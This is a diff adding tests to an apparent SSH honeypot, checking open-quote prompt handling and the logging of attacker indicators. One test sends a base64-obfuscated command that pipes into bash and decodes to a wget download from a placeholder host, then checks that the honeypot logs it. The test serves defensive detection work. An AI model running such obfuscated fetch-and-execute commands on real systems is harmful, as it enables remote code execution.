@@ -471,6 +471,48 @@ async def test_engine_interactive_prompt_follows_cwd(make_honeypot):
     assert proc.exit_status == 4
 
 
+async def test_engine_open_quote_shows_ps2(make_honeypot):
+    # ref-ubuntu bytes after Enter on an incomplete line: CR LF, paste mode off,
+    # paste mode on, "> " (no PROMPT_COMMAND, no PS0 until the command is complete)
+    hp, _ = await make_honeypot(engine=True)
+    async with await connect(hp.port) as conn:
+        proc = await conn.create_process(term_type="vt100", term_size=(80, 24))
+        await read_until(proc.stdout, PROMPT)
+        proc.stdin.write('echo "a\r')
+        seen = await read_until(proc.stdout, "\x1b[?2004h> ")
+        assert seen.endswith('echo "a\r\n\x1b[?2004l\r\x1b[?2004h> ')
+        proc.stdin.write('b"\r')
+        seen = await read_until(proc.stdout, PROMPT)
+        assert "a\r\nb\r\n" in seen
+        proc.stdin.write("exit\r")
+        await asyncio.wait_for(proc.wait_closed(), 5)
+
+
+async def test_engine_logs_iocs_from_exec(make_honeypot):
+    hp, log = await make_honeypot(engine=True)
+    async with await connect(hp.port) as conn:
+        result = await asyncio.wait_for(conn.run("echo d2dldCBodHRwOi8veC95 | base64 -d | bash"), 5)
+    assert result.exit_status == 4
+    assert "wget: unable to resolve host address" in result.stderr
+    (decoded,) = events_of(log, "mirage.ioc.decoded")
+    assert decoded["decoded"] == "wget http://x/y"
+    (download,) = events_of(log, "cowrie.session.file_download")
+    assert (download["url"], download["outfile"]) == ("http://x/y", "/root/y")
+    assert "session" in download and "src_ip" in download
+
+
+async def test_engine_shell_without_pty_reports_open_quote_at_eof(make_honeypot):
+    hp, _ = await make_honeypot(engine=True)
+    async with await connect(hp.port) as conn:
+        proc = await conn.create_process()
+        proc.stdin.write("echo ok\necho 'open\n")
+        proc.stdin.write_eof()
+        stdout, stderr = await asyncio.wait_for(proc.communicate(), 5)
+    assert stdout.endswith("ok\n")
+    assert stderr == "-bash: line 2: unexpected EOF while looking for matching `''\n"
+    assert proc.exit_status == 2
+
+
 async def _raw_greeting(port):
     reader, writer = await asyncio.open_connection("127.0.0.1", port)
     data = await asyncio.wait_for(reader.readline(), 5)
